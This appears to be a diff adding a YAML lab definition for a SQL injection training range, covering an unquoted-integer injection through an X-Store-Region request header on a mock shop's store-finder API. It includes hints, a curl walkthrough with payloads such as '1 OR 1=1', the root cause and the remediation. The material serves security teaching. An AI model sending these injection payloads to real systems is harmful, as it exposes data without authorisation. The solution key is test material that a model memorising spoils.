@@ -1,0 +1,90 @@
+# REST-02 — Store finder region header
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-02
+order: 25
+title: Store finder region header
+category: rest-api
+technique: where
+api: rest
+difficulty: Beginner
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: The value that changes the query is a request header, not a parameter.
+scenario: >-
+  The apps' store finder sends the region they worked out from the device location in an <code>X-Store-Region</code>
+  header. The API pastes that header into its query as a number.
+objective: >-
+  Make the store finder return NexaMart locations that are not public (distribution centres and internal sites,
+  <code>stores.is_public = 0</code>).
+application:
+  feature: api.stores.region_header
+  feature_name: Mobile API store finder
+  route: GET /api/v2/stores
+  parameter: X-Store-Region (request header)
+  query_context: Unquoted integer in WHERE s.is_public = 1 AND s.region_id = …
+  verbose_errors: false
+  entry_point: /api/v2/stores
+completion:
+  validator: internal_store_rows
+  condition: The store finder returned at least one non-public location.
+  evidence: The cells of the store query's rows are checked for the names of stores whose is_public flag is 0.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+learning_objectives:
+- Treat request headers documented in an API description as input like any parameter.
+- Exploit a numeric context, where there is no quote to close.
+accounts: []
+hints:
+- Read the <code>/stores</code> entry in <code>/api/openapi.json</code>. Where does the region go?
+- 'Compare <code>X-Store-Region: 1</code> with <code>X-Store-Region: 1 AND 1=1</code> and <code>1 AND 1=2</code>.'
+- The value is a number, so add a condition that is always true.
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The OpenAPI document describes the region as a header parameter:'
+    code: curl -s "$SHOP/api/openapi.json" | python3 -m json.tool | grep -B2 -A6 X-Store-Region
+  - text: 'Region 1 gives the two Northeast stores. A false condition changes the answer, so the header reaches the SQL:'
+    code: |-
+      curl -s -b "$C" -H 'X-Store-Region: 1' "$SHOP/api/v2/stores"
+      curl -s -b "$C" -H 'X-Store-Region: 1 AND 1=2' "$SHOP/api/v2/stores"
+  - text: 'An always-true condition after the AND returns every row, public or not:'
+    code: "curl -s -b \"$C\" -H 'X-Store-Region: 1 OR 1=1' \"$SHOP/api/v2/stores\""
+  - text: The Edison and Reno distribution centres, the returns hub and the HQ employee store appear. Solved.
+source_to_sink:
+- 'Source: X-Store-Region (request header) — sent to GET /api/v2/stores.'
+- 'Feature: Mobile API store finder.'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to stores_in_region(); otherwise the parameterised
+  stores_in_region() in repositories/api.py runs, after checking that the header is a number.
+- >-
+  Sink: the value is concatenated into the SQL text (Unquoted integer in WHERE s.is_public = 1 AND s.region_id = …)
+  and executed by Database.raw() on PostgreSQL 16, as this lab's own least-privilege account.
+- 'Observed: The store finder returned at least one non-public location.'
+root_cause: >-
+  The handler builds its SQL statement by inserting the header value directly into the query text. Because OR binds
+  more loosely than AND, <code>1 OR 1=1</code> turns the whole WHERE clause true and drops the is_public filter. Header
+  values are as attacker-controlled as query parameters.
+remediation: >-
+  Convert the header to an integer and pass it as a driver parameter (%s placeholder), as the secure
+  stores_in_region() does; reject anything else with 400. Defence in depth: a least-privilege database account per
+  application, statement timeouts and generic error answers.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-02
+  vulnerable: nexamart.storefront.vulnerable.api_rest.stores_in_region
+  secure: nexamart.storefront.repositories.api.stores_in_region
+regression_test: tests/test_labs.py::x_rest02
